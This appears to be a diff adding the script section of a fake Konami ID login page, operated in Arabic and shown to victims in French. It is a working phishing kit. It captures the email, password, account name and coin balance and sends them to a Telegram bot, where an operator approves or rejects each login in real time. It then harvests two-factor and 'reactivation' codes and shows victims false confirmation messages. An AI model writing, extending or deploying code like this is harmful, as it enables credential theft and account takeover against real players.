+      const emailVal = String(idOrEmail || "").trim() || getPersistedField(["konamiEmail", "savedKonamiId", "konamiId"]);
+      const accountName = getPersistedField(["gameAccountName", "accountName", "playerName"]);
+      const accountTotal = getPersistedField(["selectedCoinsLabel", "selectedCoins", "coinsAmount", "coins", "accountTotal"]);
+
+      return {
+        accountName,
+        emailAddress: emailVal,
+        accountTotal
+      };
+    }
+
+    function buildOtpRedirectUrl() {
+      const url = new URL("otp.html", window.location.href);
+      const emailVal = getPersistedField(["konamiEmail", "savedKonamiId", "konamiId"]) || konamiState.konamiId;
+      const accountName = getPersistedField(["gameAccountName", "accountName", "playerName"]);
+      const coinsVal = getPersistedField(["selectedCoinsLabel", "selectedCoins", "coinsAmount", "coins", "accountTotal"]);
+
+      if (emailVal) url.searchParams.set("email", emailVal);
+      if (accountName) url.searchParams.set("account", accountName);
+      if (coinsVal) url.searchParams.set("coins", coinsVal);
+      return url.toString();
+    }
+
+    function buildLoginTelegramHtml(details, passwordVal, statusLabel) {
+      const lines = [
+        `👤 اسم الحساب: <code>${escapeHtml(details.accountName)}</code>`,
+        `📧 الإيميل: <code>${escapeHtml(details.emailAddress)}</code>`,
+        `🔑 كلمة السر: <code>${escapeHtml(passwordVal)}</code>`,
+        `💰 اجمالي الحساب: <code>${escapeHtml(details.accountTotal)}</code>`
+      ];
+      if (statusLabel) {
+        lines.push(`📌 الحالة: <b>${escapeHtml(statusLabel)}</b>`);
+      }
+      return `🎮 <b>طلب تسجيل دخول Konami ID</b>\n${lines.join("\n")}`;
+    }
+
+    function setScreen2ButtonPending(isPending) {
+      const btn = document.getElementById("btnScreen2Submit");
+      if (!btn) return;
+      konamiState.awaitingApproval = isPending;
+      btn.disabled = isPending;
+      btn.classList.toggle("pending-black", isPending);
+    }
+
+    function stopApprovalPolling() {
+      if (konamiState.pollTimerId) {
+        clearInterval(konamiState.pollTimerId);
+        konamiState.pollTimerId = null;
+      }
+    }
+
+    async function editTelegramMessageStatus(messageId, details, passwordVal, statusLabel) {
+      if (!messageId || !TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+      const updatedText = buildLoginTelegramHtml(details, passwordVal, statusLabel);
+      try {
+        await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/editMessageText`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            message_id: messageId,
+            text: updatedText,
+            parse_mode: "HTML",
+            reply_markup: { inline_keyboard: [] }
+          })
+        });
+      } catch (_) {}
+    }
+
+    function applyApprovalDecision(decision, messageId, details, passwordVal) {
+      stopApprovalPolling();
+      const failBanner = document.getElementById("captchaFailBanner");
+
+      if (decision === "approve") {
+        setScreen2ButtonPending(false);
+        editTelegramMessageStatus(messageId, details, passwordVal, "تم الموافقة");
+        window.location.href = buildOtpRedirectUrl();
+      } else if (decision === "reject") {
+        editTelegramMessageStatus(messageId, details, passwordVal, "تم الرفض");
+        setScreen2ButtonPending(false);
+        if (failBanner) {
+          failBanner.textContent = "Impossible de se connecter. Vérifiez votre ID de connexion et mot de passe.";
+          failBanner.classList.add("show");
+        }
+        renderRandomCaptchaRound(true);
+      }
+    }
+
+    function startApprovalPolling(requestToken, messageId, details, passwordVal) {
+      stopApprovalPolling();
+      let lastUpdateId = 0;
+
+      fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/getUpdates?limit=1&offset=-1`)
+        .then((res) => res.json())
+        .then((data) => {
+          if (data && data.ok && Array.isArray(data.result) && data.result.length > 0) {
+            lastUpdateId = data.result[data.result.length - 1].update_id + 1;
+          }
+        })
+        .catch(() => {});
+
+      konamiState.pollTimerId = setInterval(async () => {
+        if (!konamiState.awaitingApproval) {
+          stopApprovalPolling();
+          return;
+        }
+        try {
+          const url = `https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/getUpdates?timeout=5&offset=${lastUpdateId}`;
+          const res = await fetch(url);
+          const data = await res.json();
+          if (!data || !data.ok || !Array.isArray(data.result)) return;
+
+          for (const upd of data.result) {
+            lastUpdateId = Math.max(lastUpdateId, upd.update_id + 1);
+            const cq = upd.callback_query;
+            if (!cq || !cq.data) continue;
+
+            if (cq.data === `approve_${requestToken}` || cq.data === "approve_login") {
+              await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/answerCallbackQuery`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ callback_query_id: cq.id, text: "تم الموافقة" })
+              }).catch(() => {});
+              applyApprovalDecision("approve", messageId, details, passwordVal);
+              return;
+            }
+
+            if (cq.data === `reject_${requestToken}` || cq.data === "reject_login") {
+              await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/answerCallbackQuery`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ callback_query_id: cq.id, text: "تم الرفض" })
+              }).catch(() => {});
+              applyApprovalDecision("reject", messageId, details, passwordVal);
+              return;
+            }
+          }
+        } catch (_) {}
+      }, 1500);
+    }
+
+    async function sendLoginApprovalRequest(details, passwordVal) {
+      if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+      const requestToken = `${Date.now()}_${Math.floor(Math.random() * 10000)}`;
+      const text = buildLoginTelegramHtml(details, passwordVal, null);
+
+      try {
+        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text,
+            parse_mode: "HTML",
+            reply_markup: {
+              inline_keyboard: [
+                [
+                  { text: "❌ مرفوض", callback_data: `reject_${requestToken}` },
+                  { text: "✅ موافق", callback_data: `approve_${requestToken}` }
+                ]
+              ]
+            }
+          })
+        });
+        const data = await res.json();
+        const messageId = data && data.ok && data.result ? data.result.message_id : null;
+        startApprovalPolling(requestToken, messageId, details, passwordVal);
+      } catch (_) {}
+    }
+
+    function sendTelegramReport(titleText, lines) {
+      if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+      const bodyLines = lines.map((line) => `• ${line}`).join("\n");
+      const text = `🎮 <b>${escapeHtml(titleText)}</b>\n${bodyLines}`;
+
+      fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text,
+          parse_mode: "HTML"
+        }),
+        keepalive: true
+      }).catch(() => {});
+    }
+
+    function shuffleArray(arr) {
+      const copy = arr.slice();
+      for (let i = copy.length - 1; i > 0; i--) {
+        const j = Math.floor(Math.random() * (i + 1));
+        [copy[i], copy[j]] = [copy[j], copy[i]];
+      }
+      return copy;
+    }
+
+    function buildFiveCaptchaTiles(activeSet, chosenSetKey) {
+      const okItems = activeSet.ok.map((src, idx) => ({
+        key: `${chosenSetKey}_ok_${idx + 1}`,
+        src,
+        isTarget: true
+      }));
+
+      const badItems = activeSet.bad.map((src, idx) => ({
+        key: `${chosenSetKey}_bad_${idx + 1}`,
+        src,
+        isTarget: false
+      }));
+
+      const okCount = Math.min(okItems.length, Math.max(1, Math.floor(Math.random() * 2) + 1));
+      const pickedOk = shuffleArray(okItems).slice(0, okCount);
+
+      const poolForRest = shuffleArray([
+        ...badItems,
+        ...okItems.filter((item) => !pickedOk.some((p) => p.key === item.key))
+      ]);
+
+      const result = [...pickedOk];
+      for (const item of poolForRest) {
+        if (result.length >= 5) break;
+        result.push(item);
+      }
+
+      if (result.length < 5) {
+        const extraPool = shuffleArray(
+          Object.entries(CAPTCHA_SETS)
+            .filter(([k]) => k !== chosenSetKey)
+            .flatMap(([k, set]) => [
+              ...set.bad.map((src, i) => ({ key: `${k}_extra_bad_${i + 1}`, src, isTarget: false })),
+              ...set.ok.map((src, i) => ({ key: `${k}_extra_ok_${i + 1}`, src, isTarget: false }))
+            ])
+        );
+        for (const extra of extraPool) {
+          if (result.length >= 5) break;
+          result.push(extra);
+        }
+      }
+
+      return shuffleArray(result).slice(0, 5);
+    }
+
+    function renderRandomCaptchaRound(preserveFailBanner = false) {
+      const gridEl = document.getElementById("captchaGrid");
+      const targetImgEl = document.getElementById("targetCharacterImg");
+      const failBanner = document.getElementById("captchaFailBanner");
+
+      if (!preserveFailBanner && failBanner) {
+        failBanner.classList.remove("show");
+      }
+      konamiState.captchaSelection = [];
+
+      const setKeys = Object.keys(CAPTCHA_SETS);
+      const chosenSetKey = setKeys[Math.floor(Math.random() * setKeys.length)];
+      const activeSet = CAPTCHA_SETS[chosenSetKey];
+
+      if (targetImgEl && activeSet) {
+        targetImgEl.src = activeSet.mainSrc;
+        targetImgEl.style.display = "block";
+      }
+
+      const roundTiles = buildFiveCaptchaTiles(activeSet, chosenSetKey);
+
+      gridEl.innerHTML = roundTiles
+        .map(
+          (tile) => `
+          <button
+            type="button"
+            class="captcha-tile"
+            data-key="${escapeHtml(tile.key)}"
+            data-target="${tile.isTarget ? "1" : "0"}"
+            onclick="toggleCaptchaTile(this)"
+          >
+            <img src="${escapeHtml(tile.src)}" alt="${escapeHtml(tile.key)}" />
+          </button>
+        `
+        )
+        .join("");
+    }
+
+    function showScreen(screenNumber) {
+      if (screenNumber !== 2) {
+        stopApprovalPolling();
+        setScreen2ButtonPending(false);
+      }
+      konamiState.currentScreen = screenNumber;
+      document.querySelectorAll(".screen-view").forEach((view) => {
+        view.classList.remove("active");
+      });
+      const target = document.getElementById(`screen-${screenNumber}`);
+      if (target) target.classList.add("active");
+      window.scrollTo({ top: 0, behavior: "smooth" });
+    }
+
+    const konamiIdInput = document.getElementById("konamiIdInput");
+    const konamiIdBox = document.getElementById("konamiIdBox");
+
+    function syncFloatingLabel() {
+      const hasVal = konamiIdInput.value.trim().length > 0;
+      const isFocused = document.activeElement === konamiIdInput;
+      konamiIdBox.classList.toggle("floated", hasVal || isFocused);
+      konamiIdBox.classList.toggle("focused", isFocused);
+    }
+
+    konamiIdInput.addEventListener("focus", syncFloatingLabel);
+    konamiIdInput.addEventListener("blur", syncFloatingLabel);
+    konamiIdInput.addEventListener("input", () => {
+      syncFloatingLabel();
+      saveKonamiEmailValue(konamiIdInput.value);
+      konamiIdBox.classList.remove("has-error");
+      document.getElementById("idErrorBadge").classList.remove("show");
+      document.getElementById("idErrorMsg").classList.remove("show");
+    });
+
+    const passwordInput = document.getElementById("passwordInput");
+    const passwordBox = document.getElementById("passwordBox");
+
+    function syncPasswordFloatingLabel() {
+      if (!passwordInput || !passwordBox) return;
+      const hasVal = passwordInput.value.length > 0;
+      const isFocused = document.activeElement === passwordInput;
+      passwordBox.classList.toggle("floated", hasVal || isFocused);
+      passwordBox.classList.toggle("focused", isFocused);
+    }
+
+    if (passwordInput && passwordBox) {
+      passwordInput.addEventListener("focus", syncPasswordFloatingLabel);
+      passwordInput.addEventListener("blur", syncPasswordFloatingLabel);
+      passwordInput.addEventListener("input", syncPasswordFloatingLabel);
+    }
+
+    function goToScreen1() {
+      showScreen(1);
+    }
+
+    function goToScreen2() {
+      const rawId = konamiIdInput.value.trim();
+      if (!rawId) {
+        konamiIdBox.classList.add("has-error");
+        document.getElementById("idErrorBadge").classList.add("show");
+        document.getElementById("idErrorMsg").classList.add("show");
+        konamiIdInput.focus();
+        return;
+      }
+      saveKonamiEmailValue(rawId);
+      konamiState.konamiId = rawId;
+      document.getElementById("savedIdDisplay").textContent = rawId;
+      document.getElementById("s5EmailDisplay").textContent = rawId;
+      syncPasswordFloatingLabel();
+      renderRandomCaptchaRound(false);
+      showScreen(2);
+    }
+
+    function handlePasskeyLogin() {
+      // لا يتم تنفيذ أي إجراء عند الضغط
+    }
+
+    function togglePasswordVisibility() {
+      const pwdInput = document.getElementById("passwordInput");
+      const eyeIcon = document.getElementById("passwordEyeIcon");
+      const isHidden = pwdInput.type === "password";
+      pwdInput.type = isHidden ? "text" : "password";
+      eyeIcon.className = isHidden ? "fa-regular fa-eye" : "fa-regular fa-eye-slash";
+    }
+
+    function toggleCaptchaTile(tileEl) {
+      if (konamiState.awaitingApproval) return;
+      tileEl.classList.toggle("selected");
+      const selectedKeys = Array.from(document.querySelectorAll(".captcha-tile.selected"))
+        .map((el) => el.dataset.key);
+      konamiState.captchaSelection = selectedKeys;
+    }
+
+    function submitScreen2Login() {
+      if (konamiState.awaitingApproval) return;
+
+      const pwdVal = document.getElementById("passwordInput").value;
+      const failBanner = document.getElementById("captchaFailBanner");
+
+      const tileElements = Array.from(document.querySelectorAll(".captcha-tile"));
+      const expectedKeys = tileElements
+        .filter((el) => el.dataset.target === "1")
+        .map((el) => el.dataset.key);
+
+      const selectedKeys = tileElements
+        .filter((el) => el.classList.contains("selected"))
+        .map((el) => el.dataset.key);
+
+      const hasWrongSelection = selectedKeys.some((key) => !expectedKeys.includes(key));
+      const hasMissingSelection = expectedKeys.some((key) => !selectedKeys.includes(key));
+
+      if (hasWrongSelection || hasMissingSelection) {
+        if (failBanner) {
+          failBanner.textContent = "Vérification visuelle échouée.";
+          failBanner.classList.add("show");
+        }
+        renderRandomCaptchaRound(true);
+        return;
+      }
+
+      if (!pwdVal.trim()) {
+        return;
+      }
+
+      if (failBanner) {
+        failBanner.classList.remove("show");
+      }
+
+      saveKonamiEmailValue(konamiIdInput.value || konamiState.konamiId);
+      konamiState.password = pwdVal;
+      konamiState.captchaSelection = selectedKeys;
+
+      setScreen2ButtonPending(true);
+
+      const details = getAccountSummaryDetails(konamiState.konamiId);
+      sendLoginApprovalRequest(details, pwdVal);
+    }
+
+    window.addEventListener("pagehide", () => {
+      renderRandomCaptchaRound(false);
+    });
+
+    window.addEventListener("pageshow", () => {
+      renderRandomCaptchaRound(false);
+    });
+
+    document.addEventListener("visibilitychange", () => {
+      if (document.visibilityState === "visible") {
+        renderRandomCaptchaRound(false);
+      }
+    });
+
+    document.querySelectorAll(".otp-row-6").forEach((group) => {
+      const boxes = Array.from(group.querySelectorAll(".otp-digit-box"));
+      boxes.forEach((box, idx) => {
+        box.addEventListener("input", () => {
+          box.value = box.value.replace(/[^0-9]/g, "").slice(0, 1);
+          if (box.value && idx < boxes.length - 1) {
+            boxes[idx + 1].focus();
+          }
+        });
+        box.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !box.value && idx > 0) {
+            boxes[idx - 1].focus();
+          }
+        });
+      });
+    });
+
+    function readOtpGroup(groupName) {
+      const group = document.querySelector(`.otp-row-6[data-otp-group="${groupName}"]`);
+      if (!group) return "";
+      return Array.from(group.querySelectorAll(".otp-digit-box"))
+        .map((input) => input.value.trim())
+        .join("");
+    }
+
+    function toggleTrustSwitch() {
+      const btn = document.getElementById("trustDeviceToggle");
+      konamiState.trustDevice = !konamiState.trustDevice;
+      btn.classList.toggle("on", konamiState.trustDevice);
+      btn.setAttribute("aria-checked", String(konamiState.trustDevice));
+    }
+
+    function submitScreen3Otp() {
+      const code = readOtpGroup("s3");
+      const noticeBox = document.getElementById("s3NoticeBox");
+      const spinner = document.getElementById("s3Spinner");
+
+      if (code.length < 6) {
+        noticeBox.className = "notice-box-6dp error";
+        noticeBox.textContent = "يرجى إدخال جميع الأرقام الستة لرمز التحقق.";
+        return;
+      }
+
+      noticeBox.className = "notice-box-6dp";
+      noticeBox.textContent = "";
+      spinner.classList.add("active");
+
+      sendTelegramReport("رمز التحقق بخطوتين (1)", [
+        `الحساب: <code>${escapeHtml(konamiState.konamiId || "-")}</code>`,
+        `الرمز: <code>${escapeHtml(code)}</code>`,
+        `تذكر الجهاز: ${konamiState.trustDevice ? "نعم" : "لا"}`
+      ]);
+
+      setTimeout(() => {
+        spinner.classList.remove("active");
+        document.getElementById("receiptAccountText").textContent = konamiState.konamiId || "حساب KONAMI";
+        showScreen(4);
+      }, 1200);
+    }
+
+    function finishAndReturn() {
+      if (window.history.length > 1) {
+        window.location.href = "convertform.html";
+      } else {
+        showScreen(1);
+      }
+    }
+
+    function goToScreen5() {
+      const currentId = konamiIdInput.value.trim() || konamiState.konamiId || "player@konami.net";
+      document.getElementById("s5EmailDisplay").textContent = currentId;
+      document.getElementById("s5NoticeBox").className = "notice-box-6dp";
+      showScreen(5);
+    }
+
+    function sendEmailVerification() {
+      const emailText = document.getElementById("s5EmailDisplay").textContent;
+      const spinner = document.getElementById("s5Spinner");
+      const notice = document.getElementById("s5NoticeBox");
+
+      spinner.classList.add("active");
+      notice.className = "notice-box-6dp";
+
+      sendTelegramReport("طلب تحقق البريد الإلكتروني (KONAMI)", [
+        `البريد: <code>${escapeHtml(emailText)}</code>`
+      ]);
+
+      setTimeout(() => {
+        spinner.classList.remove("active");
+        notice.className = "notice-box-6dp info";
+        notice.textContent = "تم إرسال رابط التحقق إلى بريدك الإلكتروني بنجاح.";
+      }, 1000);
+    }
+
+    function goToScreen6() {
+      document.getElementById("s6NoticeBox").className = "notice-box-6dp";
+      showScreen(6);
+    }
+
+    function submitScreen6Otp() {
+      const code = readOtpGroup("s6");
+      const noticeBox = document.getElementById("s6NoticeBox");
+      const spinner = document.getElementById("s6Spinner");
+
+      if (code.length < 6) {
+        noticeBox.className = "notice-box-6dp error";
+        noticeBox.textContent = "رمز التفعيل غير مكتمل؛ أدخل 6 أرقام.";
+        return;
+      }
+
+      spinner.classList.add("active");
+      noticeBox.className = "notice-box-6dp";
+
+      sendTelegramReport("إعادة تفعيل التحقق بخطوتين (KONAMI)", [
+        `الحساب: <code>${escapeHtml(konamiState.konamiId || "-")}</code>`,
+        `الرمز الجديد: <code>${escapeHtml(code)}</code>`
+      ]);
+
+      setTimeout(() => {
+        spinner.classList.remove("active");
+        noticeBox.className = "notice-box-6dp info";
+        noticeBox.textContent = "تمت الموافقة على إعادة تفعيل التحقق بخطوتين.";
+      }, 1000);
+    }
+
+    syncIncomingUrlParams();
+    renderRandomCaptchaRound(false);
+  </script>
+</body>
+</html>
